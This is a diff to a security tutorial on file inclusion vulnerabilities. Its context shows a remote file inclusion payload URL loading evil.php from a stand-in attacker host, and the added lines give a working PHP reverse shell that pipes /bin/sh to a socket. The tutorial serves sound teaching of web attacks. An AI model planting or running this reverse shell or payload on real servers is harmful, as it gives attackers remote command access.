@@ -375,7 +375,16 @@ Exactly like in the case of **Local File Inclusion**, where the attacker is able
 
 Payload: `http://example.com/?file=http://attacker.example.com/evil.php`  
 
-**Note:** Even though some web servers run as **root** (**which is a very bad practice**), most of them run as a special user (**www-data**) which doesn’t have root privileges. This means that getting a reverse shell on a web server will grant you only the rights of the user running the website. In order to get root access on the machine, further **privilege escalation** methods should be employed, such as looking for **SUID binaries**. As this exceeds the scope of this session, you can read more here: [Linux Privilege Escalation](https://payatu.com/guide-linux-privilege-escalation).
+**Note:** Even though some web servers run as **root** (**which is a very bad practice**), most of them run as a special user (**www-data**) which doesn’t have root privileges. This means that getting a reverse shell on a web server will grant you only the rights of the user running the website. In order to get root access on the machine, further **privilege escalation** methods should be employed, such as looking for **SUID binaries**. As this exceeds the scope of this session, you can read more here: [Linux Privilege Escalation](https://payatu.com/guide-linux-privilege-escalation).  
+  
+### Example of a simple reverse shell in PHP:
+
+```php
+<?php
+    $sock = fsockopen("127.0.0.1",1234);
+    $proc = proc_open("/bin/sh -i", array(0=>$sock, 1=>$sock, 2=>$sock), $pipes);
+?>
+```  
   
 # Wrap-up
 
